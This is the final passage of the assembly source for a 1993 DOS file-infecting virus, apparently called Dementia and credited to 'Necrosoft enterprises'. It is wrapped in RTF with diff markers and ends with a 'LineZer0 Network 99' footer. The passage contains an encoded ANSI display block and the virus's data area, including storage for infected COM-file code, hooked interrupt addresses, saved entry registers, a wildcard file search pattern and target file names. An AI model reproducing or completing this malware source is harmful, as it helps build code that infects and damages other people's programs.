+\par \tab      db      05h,0ffh,04h,2eh,06h,0ffh,04h,0f0h,05h,0dbh,01h,0dbh,01h
+\par \tab      db      0ffh,07h,7eh,00h,0ffh,07h,87h,06h,0ffh,05h,98h,04h,0ffh
+\par \tab      db      05h,0b9h,04h,0ffh,0eh,5ch,05h,0ffh,04h,4ah,04h,0ffh,0ah
+\par \tab      db      0c8h,04h,0dbh,0ffh,05h,23h,06h,0ffh,04h,0dch,05h,0ffh,06h
+\par \tab      db      2ch,06h,0ffh,06h,0fah,05h,0ffh,06h,5ch,05h,0ffh,04h,42h
+\par \tab      db      03h,0ffh,16h,0aeh,01h,0ffh,0ah,50h,06h,0ffh,04h,2eh,06h
+\par \tab      db      0ffh,0ch,62h,06h,0ffh,0dh,0d4h,03,0ffh,09h,33h,03h,0ffh
+\par \tab      db      0ah,0e6h,04h,0ffh,0eh,0b6h,01h,0ffh,14h,0ah,07h,0ffh,0eh
+\par \tab      db      20h,07h,0ffh,07h,36h,03h,0ffh,0bh,5dh,07h,0ffh,0eh,0eh
+\par \tab      db      07h,0ffh,18h,0ach,01h,0deh,0ffh,05h,85h,06h,0ffh,06h,0dch
+\par \tab      db      05h,0ffh,04h,24h,06h,0ffh,20h,0a6h,03h,0ffh,73h,52h,01h
+\par \tab      db      0ffh,04h,0bbh,06h,01h,0dbh,01h,0ffh,1ch,0a2h,07h,28h,09h
+\par \tab      db      35h,01h,31h,01h,32h,01h,29h,09h,50h,01h,52h,01h,49h,01h
+\par \tab      db      2dh,09h,56h,01h,41h,01h,54h,01h,45h,0ffh,05h,87h,06h,0fah
+\par \tab      db      0fh,0ffh,04h,00h,00h,30h,09h,20h,07h,64h,01h,61h,01h,79h
+\par \tab      db      01h,20h,07h,77h,01h,61h,01h,72h,01h,65h,01h,73h,0ffh,0bh
+\par \tab      db      73h,08h,56h,01h,2dh,01h,58h,0ffh,07h,87h,06h,0ffh,29h
+\par \tab      db      0d2h,02h,01h,0dch,0ffh,05h,39h,08h,0dfh,0ffh,23h,0a3h,08h
+\par \tab      db      38h,09h,30h,09h,0ffh,04h,7eh,08h,6dh,01h,65h,01h,67h,0ffh
+\par \tab      db      05h,91h,08h,6fh,01h,6eh,01h,6ch,01h,69h,01h,6eh,01h,65h
+\par \tab      db      0ffh,0bh,73h,08h,55h,01h,53h,01h,52h,01h,20h,07h,44h,01h
+\par \tab      db      75h,01h,61h,01h,6ch,01h,20h,07h,31h,09h,36h,09h,2eh,01h
+\par \tab      db      38h,09h,6bh,0ffh,29h,0a3h,08h,0ffh,04h,0d2h,08h,0ffh,04h
+\par \tab      db      0d4h,08h,0dfh,0ffh,05h,3dh,08h,0ffh,8eh,0a4h,07h,0ffh,22h
+\par \tab      db      70h,07h,0ffh,40h,00h,00h,2dh,07h,5ch,0fh,2dh,07h,20h,07h
+\par \tab      db      50h,0fh,73h,0bh,79h,03h,63h,03h,68h,09h,6fh,01h,74h,0fh
+\par \tab      db      65h,0bh,0ffh,04h,76h,0ah,20h,07h,3ch,08h,49h,0fh,6dh,0bh
+\par \tab      db      61h,03h,67h,09h,65h,01h,3eh,08h,0ffh,04h,66h,0ah,2fh,0ffh
+\par \tab      db      05h,6bh,0ah,20h,07h
+\par ansi_end:
+\par file_end:
+\par temp_file    db      '!#TEMP#!',00h      ; Temporary file
+\par request_iva  db      'REQUEST.IVA',00h   ; REQUEST.IVA
+\par filename     db      0dh dup(?) \tab  ; Filename
+\par receipt_iva  db      'RECEIPT.IVA ',00h  ; RECEIPT.IVA
+\par callfast_com db      'CALLFAST.COM',00h  ; CALLFAST.COM
+\par file_specifi db      '*.*',00h           ; File specification
+\par origin_code  db      0cdh,21h,? \tab  ; Original code of infected COM file
+\par int21_addr   dd      ?\tab \tab \tab  ; Address of interrupt 21h
+\par int24_addr   dd      ?\tab \tab \tab  ; Address of interrupt 24h
+\par com_or_exe   db      00h\tab \tab  ; COM or EXE executable
+\par stack_ptr    dw      ?\tab \tab \tab  ; Original stack pointer
+\par stack_seg    dw      ?\tab \tab \tab  ; Original stack segment
+\par instruct_ptr dw      ?\tab \tab \tab  ; Original instruction pointer
+\par code_seg     dw      ?\tab \tab \tab  ; Original code segment
+\par initial_ip   dw      ?\tab \tab \tab  ; Initial IP
+\par initial_cs   dw      ?\tab \tab \tab  ; Initial CS relative to start of ...
+\par code_seg_    dw      ?\tab \tab \tab  ; Code segment
+\par tst_filesize dw      00h\tab \tab  ; Test or don't test filesize
+\par \tab      db      'Dementia]',00h
+\par \tab      db      'Copyright 1993 Necrosoft enterprises  -  All rights reserved',00h
+\par \tab      db      'I am the man that walks alone',0dh,0ah
+\par \tab      db      'And when I''m walking a dark road',0dh,0ah
+\par \tab      db      'At night or strolling through the park',0dh,0ah
+\par \tab      db      'When the light begins to change',0dh,0ah
+\par \tab      db      'I sometimes feel a little strange',0dh,0ah
+\par \tab      db      'A little anxious when it''s dark',0dh,0ah,00h
+\par crypt_begin:
+\par code_end:
+\par data_end:
+\par 
+\par end\tab      code_begin
+\par =-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+\par }
+ 
